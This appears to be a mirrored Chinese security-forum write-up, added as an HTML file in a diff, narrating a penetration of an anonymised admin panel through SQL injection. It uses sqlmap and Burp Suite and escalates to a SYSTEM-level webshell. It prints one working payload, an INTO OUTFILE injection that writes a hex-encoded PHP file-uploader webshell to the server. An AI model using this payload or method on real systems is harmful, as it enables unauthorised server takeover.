@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记一次愉快的渗透</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记一次愉快的渗透</h1>
+
+<div class="meta">
+
+作者：cHr1s
+
+<br>
+
+发布时间：2020-08-10 16:58:12
+
+<br>
+
+浏览：7332
+
+&nbsp;&nbsp;
+
+评论：54
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记一次愉快的渗透</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-08-10 16:58:12</span>
+<span class="meta_comments"><a href="articles-57422.html#comments">54</a></span>
+                        <span class="meta_author"><a href="members-profile-13312.html" title="cHr1s" rel="author" class="article-meta-data"><i class="fa fa-user"></i>cHr1s</a></span>
+                        <span class="meta_eyes">7332</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="3"><strong>写在前面</strong></font><br>
+戏精附身，不喜勿喷，各位看官，高抬贵手。<br>
+<br>
+<font size="3"><strong>娓娓道来</strong></font><br>
+目标站：<a href="https://www.t00ls.com/" target="_blank">www.xxxx.xxx</a><br>
+<br>
+渗透的本质是信息收集，此处省略信息收集过程一万字。。。<br>
+<br>
+打开目标资产范围内的某个网站，页面是这个样子滴：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081016524173209755cc653c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081016524173209755cc653c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+后台管理系统？无验证码？弱口令、爆破、sqli组合套餐安排一下！发现有惊喜：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101652156c9fe3553d32ed.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101652156c9fe3553d32ed.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这咱不得伺候着？掏出sqlmap，梭他！<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101653d38c7e1aee79dce0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101653d38c7e1aee79dce0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+哦豁，这就整出来了？来一发is-dba:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081016537b605844e694e6ff.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081016537b605844e694e6ff.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+渗透的本质是信息收集，渗透的核心却是——运气！哈哈os-shell整起：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/200810165380532ef0566212a5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/200810165380532ef0566212a5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+不出意外，失败了，生活不可能总是一帆风顺呀。访问一下sqlmap上传的几个php文件：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101653149b5634c1005f59.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101653149b5634c1005f59.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081016542770bf2496e27428.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081016542770bf2496e27428.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+文件在的，但是访问空白？莫慌，祭出神器burpsuite，手工给他安排一下子。<br>
+先把sqlmap的payload给他抠出来：<div id="code0"><pre><code>' LIMIT 0,1 INTO OUTFILE 'C:/****/tmpuqiun.php' LINES TERMINATED BY 0x3c3f7068700a69662028697373657428245f524551554553545b2275706c6f6164225d29297b246469723d245f524551554553545b2275706c6f6164446972225d3b6966202870687076657273696f6e28293c27342e312e3027297b2466696c653d24485454505f504f53545f46494c45535b2266696c65225d5b226e616d65225d3b406d6f76655f75706c6f616465645f66696c652824485454505f504f53545f46494c45535b2266696c65225d5b22746d705f6e616d65225d2c246469722e222f222e2466696c6529206f722064696528293b7d656c73657b2466696c653d245f46494c45535b2266696c65225d5b226e616d65225d3b406d6f76655f75706c6f616465645f66696c6528245f46494c45535b2266696c65225d5b22746d705f6e616d65225d2c246469722e222f222e2466696c6529206f722064696528293b7d4063686d6f6428246469722e222f222e2466696c652c30373535293b6563686f202246696c652075706c6f61646564223b7d656c7365207b6563686f20223c666f726d20616374696f6e3d222e245f5345525645525b225048505f53454c46225d2e22206d6574686f643d504f535420656e63747970653d6d756c7469706172742f666f726d2d646174613e3c696e70757420747970653d68696464656e206e616d653d4d41585f46494c455f53495a452076616c75653d313030303030303030303e3c623e73716c6d61702066696c652075706c6f616465723c2f623e3c62723e3c696e707574206e616d653d66696c6520747970653d66696c653e3c62723e746f206469726563746f72793a203c696e70757420747970653d74657874206e616d653d75706c6f61644469722076616c75653d433a2f78616d70702f6874646f63732f3e203c696e70757420747970653d7375626d6974206e616d653d75706c6f61642076616c75653d75706c6f61643e3c2f666f726d3e223b7d3f3e0a-- -</code></pre></div>上bp，先写个phpinfo上去：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081016552f420411ea334f5a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081016552f420411ea334f5a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/200810165536bfde8ca6d4579a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/200810165536bfde8ca6d4579a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这啥子意思？直接给管理员账密？（后来试了一下，还真登进去了，这是什么原理，有大佬解惑吗？）php代码也混乱了。不急，后缀改成txt看下情况：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101655da6f6165587e6c39.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101655da6f6165587e6c39.jpg" class="size-full visible animated" width="475px"></a></div><br>
+<br>
+php前面的标签被吃掉了，那咱们给他加点料看看：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/200810165627ac1cb737817ab9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/200810165627ac1cb737817ab9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/200810165602c5d1300e233be5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/200810165602c5d1300e233be5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这就舒服了呀，这不就shell了吗？<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101656bc540384c158977b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101656bc540384c158977b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+what，竟然被杀了？安排个多年前的免杀一句话（代码就不贴了，过时比较久了）：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081016566667d8b8ea4bab09.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081016566667d8b8ea4bab09.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+终于有惊无险，嘻嘻嘻！whoami一看，system？管理员心好大。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008101657c2415df5d37a16b9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008101657c2415df5d37a16b9.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Research-articles.html">安全研究</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13312.html"><span>cHr1s</span></a><span class="posts">57篇文章</span><span class="posts">198篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
